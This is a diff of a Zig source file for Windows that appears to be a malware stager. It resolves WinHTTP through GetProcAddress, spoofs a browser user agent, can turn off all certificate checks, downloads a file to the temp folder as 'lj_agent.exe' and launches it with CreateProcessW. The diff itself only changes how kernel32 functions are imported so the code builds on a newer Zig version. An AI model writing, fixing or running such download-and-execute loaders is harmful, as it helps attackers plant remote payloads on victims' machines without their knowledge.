@@ -24,21 +24,28 @@ const WriteFileFn = *const fn(?*anyopaque, [*]const u8, u32, *u32, ?*anyopaque) 
 const CloseHandleFn = *const fn(?*anyopaque) callconv(.winapi) i32;
 const CreateProcessWFn = *const fn(?[*:0]const u16, ?[*:0]u16, ?*anyopaque, ?*anyopaque, i32, u32, ?*anyopaque, ?[*:0]const u16, *anyopaque, *anyopaque) callconv(.winapi) i32;
 
+// Direct kernel32 imports. Anchor these locally instead of relying on
+// std.os.windows.kernel32 re-exports, which do not exist in Zig 0.15.2
+// (LoadLibraryA / GetProcAddress / GetModuleHandleA / CloseHandle were removed).
+extern "kernel32" fn LoadLibraryA([*:0]const u8) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn GetProcAddress(?*anyopaque, [*:0]const u8) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn GetModuleHandleA(?[*:0]const u8) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn CloseHandle(?*anyopaque) callconv(.winapi) i32;
+
 fn w(comptime s: []const u8) [*c]const u16 {
     return std.unicode.utf8ToUtf16LeStringLiteral(s);
 }
 
 pub fn main() !void {
-    const kernel32 = std.os.windows.kernel32;
-    const hWinHttp = kernel32.LoadLibraryA("winhttp.dll") orelse return;
+    const hWinHttp = LoadLibraryA("winhttp.dll") orelse return;
     
-    const WinHttpOpen: WinHttpOpenFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpOpen") orelse return);
-    const WinHttpConnect: WinHttpConnectFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpConnect") orelse return);
-    const WinHttpOpenRequest: WinHttpOpenRequestFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpOpenRequest") orelse return);
-    const WinHttpSendRequest: WinHttpSendRequestFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpSendRequest") orelse return);
-    const WinHttpReceiveResponse: WinHttpReceiveResponseFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpReceiveResponse") orelse return);
-    const WinHttpReadData: WinHttpReadDataFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpReadData") orelse return);
-    const WinHttpCloseHandle: WinHttpCloseHandleFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpCloseHandle") orelse return);
+    const WinHttpOpen: WinHttpOpenFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpOpen") orelse return);
+    const WinHttpConnect: WinHttpConnectFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpConnect") orelse return);
+    const WinHttpOpenRequest: WinHttpOpenRequestFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpOpenRequest") orelse return);
+    const WinHttpSendRequest: WinHttpSendRequestFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpSendRequest") orelse return);
+    const WinHttpReceiveResponse: WinHttpReceiveResponseFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpReceiveResponse") orelse return);
+    const WinHttpReadData: WinHttpReadDataFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpReadData") orelse return);
+    const WinHttpCloseHandle: WinHttpCloseHandleFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpCloseHandle") orelse return);
 
     const hSession = WinHttpOpen(w("Mozilla/5.0"), WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, null, null, 0) orelse return;
     defer _ = WinHttpCloseHandle(hSession);
@@ -51,7 +58,7 @@ pub fn main() !void {
     defer _ = WinHttpCloseHandle(hRequest);
 
     if (secure_flag != 0) {
-        const WinHttpSetOption: WinHttpSetOptionFn = @ptrCast(kernel32.GetProcAddress(hWinHttp, "WinHttpSetOption") orelse return);
+        const WinHttpSetOption: WinHttpSetOptionFn = @ptrCast(GetProcAddress(hWinHttp, "WinHttpSetOption") orelse return);
         const WINHTTP_OPTION_SECURITY_FLAGS: u32 = 31;
         const SECURITY_IGNORE_ALL_CERT_ERRORS: u32 = 0x00000100 | 0x00000200 | 0x00001000 | 0x00002000;
         var flags: u32 = SECURITY_IGNORE_ALL_CERT_ERRORS;
@@ -67,7 +74,7 @@ pub fn main() !void {
     _ = arena.allocator(); // Keep for future use if needed, but underscore to ignore unused error
 
     var temp_path: [MAX_PATH]u16 = undefined;
-    const GetTempPathW: GetTempPathWFn = @ptrCast(kernel32.GetProcAddress(kernel32.GetModuleHandleA("kernel32.dll").?, "GetTempPathW") orelse return);
+    const GetTempPathW: GetTempPathWFn = @ptrCast(GetProcAddress(GetModuleHandleA("kernel32.dll"), "GetTempPathW") orelse return);
     _ = GetTempPathW(MAX_PATH, &temp_path);
 
     const suffix = w("lj_agent.exe");
@@ -78,13 +85,13 @@ pub fn main() !void {
     while (suffix[j] != 0) : (j += 1) { full_path[i + j] = suffix[j]; }
     full_path[i + j] = 0;
 
-    const CreateFileW: CreateFileWFn = @ptrCast(kernel32.GetProcAddress(kernel32.GetModuleHandleA("kernel32.dll").?, "CreateFileW") orelse return);
+    const CreateFileW: CreateFileWFn = @ptrCast(GetProcAddress(GetModuleHandleA("kernel32.dll"), "CreateFileW") orelse return);
     const hFile = CreateFileW(@ptrCast(&full_path), 0x40000000, 0, null, 2, 0, null) orelse return;
-    defer _ = kernel32.CloseHandle(hFile);
+    defer _ = CloseHandle(hFile);
 
     var chunk: [4096]u8 = undefined;
     var bytes_read: u32 = 0;
-    const WriteFile: WriteFileFn = @ptrCast(kernel32.GetProcAddress(kernel32.GetModuleHandleA("kernel32.dll").?, "WriteFile") orelse return);
+    const WriteFile: WriteFileFn = @ptrCast(GetProcAddress(GetModuleHandleA("kernel32.dll"), "WriteFile") orelse return);
     while (true) {
         bytes_read = 0;
         if (WinHttpReadData(hRequest, &chunk, chunk.len, &bytes_read) == 0) break;
@@ -93,10 +100,10 @@ pub fn main() !void {
         _ = WriteFile(hFile, &chunk, bytes_read, &written, null);
     }
 
-    _ = kernel32.CloseHandle(hFile);
+    _ = CloseHandle(hFile);
 
     // Execute
-    const CreateProcessW: CreateProcessWFn = @ptrCast(kernel32.GetProcAddress(kernel32.GetModuleHandleA("kernel32.dll").?, "CreateProcessW") orelse return);
+    const CreateProcessW: CreateProcessWFn = @ptrCast(GetProcAddress(GetModuleHandleA("kernel32.dll"), "CreateProcessW") orelse return);
     var si: [104]u8 = std.mem.zeroes([104]u8);
     si[0] = 104;
     var pi: [24]u8 = std.mem.zeroes([24]u8);
